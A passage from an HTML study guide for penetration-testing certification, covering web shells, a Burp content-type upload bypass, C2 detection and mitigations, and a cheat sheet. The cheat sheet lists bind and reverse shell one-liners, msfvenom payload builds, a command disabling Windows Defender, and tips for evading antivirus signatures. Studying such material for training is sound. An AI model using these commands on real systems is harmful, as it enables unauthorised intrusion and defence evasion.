+  <p>A <b>web shell</b> is a browser-driven interface to a compromised web server's OS, usually landed through a file-upload flaw (or SQLi/RFI/LFI/command injection). Externally, this is often the primary way in — perimeters are frequently hardened against SMB-style attacks but still expose web apps.</p>
+
+  <h3>Common toolkits</h3>
+  <table>
+    <tr><th>Tool</th><th>Notes</th></tr>
+    <tr><td>Laudanum</td><td>Ready-made shells across asp/aspx/jsp/php/etc; edit the file to insert your callback IP before dropping it on the target.</td></tr>
+    <tr><td>Antak (Nishang)</td><td>ASPX web shell that runs PowerShell under the hood — themed like a PowerShell console.</td></tr>
+    <tr><td>WhiteWinterWolf's PHP shell</td><td>Generic PHP web shell — handy when a target's upload form only checks the file's declared content-type.</td></tr>
+  </table>
+
+  <h3>Case study: bypassing an image-only upload filter (rConfig, PHP shell)</h3>
+  <div class="sim">
+    <div class="sim-title">Content-Type Bypass via Burp Suite</div>
+    <div class="sim-cmd">Uploading connect.php disguised as a vendor "logo"</div>
+    <div class="cols"><span>BROWSER</span><span>SERVER</span></div>
+    <div class="step"><span class="t">t0</span><span class="chip a">BROWSER</span><span class="arrow">— POST connect.php, Content-Type: application/x-php →</span><span class="chip b">SERVER</span><span class="desc">upload rejected — server only allows image types</span></div>
+    <div class="step"><span class="t">t1</span><span class="chip a">BURP</span><span class="arrow">— intercept &amp; rewrite header to Content-Type: image/gif →</span><span class="chip b">SERVER</span><span class="desc">same PHP bytes, spoofed declared type</span></div>
+    <div class="step"><span class="t">t2</span><span class="chip b">SERVER</span><span class="arrow">— 200 OK, file saved as /images/vendor/connect.php →</span><span class="chip a">BROWSER</span><span class="desc">filter only checked the header, not the actual file content</span></div>
+    <div class="step"><span class="t">t3</span><span class="chip a">BROWSER</span><span class="arrow">— GET /images/vendor/connect.php?cmd=... →</span><span class="chip b">SERVER</span><span class="desc">PHP executes server-side — non-interactive command exec in the browser</span></div>
+    <div class="verdict">VERDICT: a naive content-type check is not a file-type check — the server never validated the actual bytes it stored.</div>
+  </div>
+
+  <h3>Practical considerations when relying on a web shell</h3>
+  <ul>
+    <li>Some apps auto-delete uploads after a set window — treat it as short-lived.</li>
+    <li>Non-interactive execution makes chaining (<code>whoami &amp;&amp; hostname</code>) and file navigation clumsy and slow.</li>
+    <li>It leaves clear evidence — plan to establish a reverse shell and clean up the dropped payload afterward.</li>
+    <li>Document every file/payload name and a hash (MD5/SHA1) of what you uploaded, for the report and for your own OPSEC trail.</li>
+    <li>Strip author comments/ASCII art from public tool source before dropping it — these are easy AV/defender signatures.</li>
+  </ul>
+</div>
+
+<!-- ================= SECTION 10 ================= -->
+<div class="section" id="s10">
+  <div class="section-head"><span class="num">10</span><h2>Detection, Evasion &amp; C2</h2></div>
+  <p>Command and Control (C2) is the mechanism for continued, interactive access after initial code execution — from a bare Netcat session to encrypted, proxied, multi-hop frameworks.</p>
+
+  <h3>MITRE ATT&amp;CK tactics most relevant to this module</h3>
+  <table>
+    <tr><th>Tactic</th><th>Relevance here</th></tr>
+    <tr><td>Initial Access</td><td>Compromising a public-facing app/service (web app flaw, SMB/auth misconfig) to get a foothold.</td></tr>
+    <tr><td>Execution</td><td>The module's core focus — running attacker-supplied code via one-liners, PsExec, MSF, or an uploaded file.</td></tr>
+    <tr><td>Command &amp; Control</td><td>Maintaining and using that access, from plaintext Netcat to encrypted/obfuscated multi-hop C2.</td></tr>
+  </table>
+
+  <h3>Blue-team indicators worth knowing offensively</h3>
+  <ul>
+    <li><b>Unexpected file uploads</b> — application logs are the first place to check for a suspicious upload.</li>
+    <li><b>Anomalous CLI usage</b> — an ordinary user suddenly running <code>whoami</code> or hitting an unusual SMB share is a strong tell.</li>
+    <li><b>Anomalous network sessions</b> — heartbeat traffic on a nonstandard port (classic tell: 4444, Meterpreter's historical default) or bursts of GET/POST in a short window.</li>
+  </ul>
+
+  <h3>Mitigations defenders lean on</h3>
+  <table>
+    <tr><th>Control</th><th>Effect</th></tr>
+    <tr><td>Application sandboxing</td><td>Limits blast radius if an exposed app is compromised.</td></tr>
+    <tr><td>Least-privilege policies</td><td>Reduces what a landed shell can actually do.</td></tr>
+    <tr><td>Host segmentation / hardening</td><td>DMZ placement + STIG-style hardening slows lateral movement from a boundary host.</td></tr>
+    <tr><td>Layer 7 firewalls (DPI)</td><td>Can catch shell traffic riding on a "trusted" port like 443, unlike a plain port/IP filter.</td></tr>
+    <tr><td>Endpoint AV/EDR + patching</td><td>Blocks known payload signatures and closes the vulnerabilities this whole module exploits.</td></tr>
+  </table>
+
+  <div class="callout tip"><span class="ic">✦</span><span>Unencrypted Netcat sessions are trivially readable in a packet capture — every command and its output travels in clear text. This is the easiest possible win for a defender doing traffic inspection.</span></div>
+</div>
+
+<!-- ================= SECTION 11 — MASTER CHEAT SHEET ================= -->
+<div class="cheat-final" id="s11">
+  <div class="section-head"><span class="num">11</span><h2>Master Cheat Sheet</h2></div>
+
+  <table>
+    <tr><th>What you want</th><th>Command</th></tr>
+    <tr><td>Bind shell listener (target)</td><td><code>rm -f /tmp/f; mkfifo /tmp/f; cat /tmp/f | /bin/bash -i 2&gt;&amp;1 | nc -l &lt;ip&gt; &lt;port&gt; &gt; /tmp/f</code></td></tr>
+    <tr><td>Connect to a bind shell (attacker)</td><td><code>nc -nv &lt;target&gt; &lt;port&gt;</code></td></tr>
+    <tr><td>Reverse shell listener (attacker)</td><td><code>sudo nc -lvnp &lt;port&gt;</code></td></tr>
+    <tr><td>Windows reverse shell one-liner</td><td><code>powershell -nop -c "$client=New-Object System.Net.Sockets.TCPClient('&lt;ip&gt;',&lt;port&gt;);..."</code></td></tr>
+    <tr><td>Disable Windows Defender (lab only)</td><td><code>Set-MpPreference -DisableRealtimeMonitoring $true</code></td></tr>
+    <tr><td>Search MSF modules</td><td><code>msf6 &gt; search &lt;keyword&gt;</code></td></tr>
+    <tr><td>Select a module</td><td><code>msf6 &gt; use &lt;#|path&gt;</code></td></tr>
+    <tr><td>Show/set module options</td><td><code>options</code> / <code>set RHOSTS &lt;ip&gt;</code> / <code>set LHOST &lt;ip&gt;</code></td></tr>
+    <tr><td>Fire the exploit</td><td><code>exploit</code></td></tr>
+    <tr><td>Drop from Meterpreter to native shell</td><td><code>meterpreter &gt; shell</code></td></tr>
+    <tr><td>Build a stageless Linux ELF payload</td><td><code>msfvenom -p linux/x64/shell_reverse_tcp LHOST=&lt;ip&gt; LPORT=&lt;port&gt; -f elf &gt; out.elf</code></td></tr>
+    <tr><td>Build a Windows EXE payload</td><td><code>msfvenom -p windows/shell_reverse_tcp LHOST=&lt;ip&gt; LPORT=&lt;port&gt; -f exe &gt; out.exe</code></td></tr>
+    <tr><td>List all msfvenom payloads</td><td><code>msfvenom -l payloads</code></td></tr>
+    <tr><td>Windows OS fingerprint</td><td><code>sudo nmap -v -O &lt;target&gt;</code> (fallback: <code>-A -Pn</code>)</td></tr>
+    <tr><td>Grab service banners</td><td><code>sudo nmap -v &lt;target&gt; --script banner.nse</code></td></tr>
+    <tr><td>Check for MS17-010</td><td><code>msf6 &gt; use auxiliary/scanner/smb/smb_ms17_010</code></td></tr>
+    <tr><td>Identify current interpreter</td><td><code>ps</code> / <code>env</code></td></tr>
+    <tr><td>Spawn a TTY shell (Python)</td><td><code>python -c 'import pty; pty.spawn("/bin/sh")'</code></td></tr>
+    <tr><td>Spawn a shell (no Python)</td><td><code>/bin/sh -i</code> · <code>perl -e 'exec "/bin/sh";'</code> · <code>awk 'BEGIN{system("/bin/sh")}'</code> · <code>vim -c ':!/bin/sh'</code></td></tr>
+    <tr><td>Check privilege / permissions</td><td><code>ls -la &lt;path&gt;</code> / <code>sudo -l</code></td></tr>
+    <tr><td>Web shell via content-type bypass</td><td>Intercept upload in Burp → change <code>Content-Type</code> to an allowed image MIME → forward</td></tr>
+  </table>
+
+  <h3>Decision tree — which shell direction to reach for</h3>
+  <table>
+    <tr><th>Situation</th><th>Pick</th></tr>
+    <tr><td>You control both ends / same LAN, no firewall in the way</td><td>Bind shell — simplest to reason about</td></tr>
+    <tr><td>Realistic external/perimeter engagement</td><td>Reverse shell on a common outbound port (443, 80, 53)</td></tr>
+    <tr><td>Landed a non-interactive shell (web shell, jail shell)</td><td>Upgrade to a TTY (python pty.spawn, or whatever interpreter is present)</td></tr>
+    <tr><td>No direct network path to the target</td><td>Craft a standalone payload with msfvenom and deliver via email/upload/USB</td></tr>
+    <tr><td>Only a file-upload web vector available</td><td>Web shell (Laudanum/Antak/PHP) → pivot to a full reverse shell once landed</td></tr>
+  </table>
+
+  <div class="callout tip"><span class="ic">✦</span><span>Print/pin the cheat sheet table above and keep the simulation boxes in mind whenever a payload gets blocked — think about whether it's a network control (firewall/NAT), a host control (AV/EDR), or a code-signature problem before reaching for a bigger hammer.</span></div>
+</div>
+
+<div class="footer-note">CPTS · Module 04 — Shells &amp; Payloads · Personal study reference, compiled from HTB Academy course material</div>
+
+</div>
+</body>
+</html>
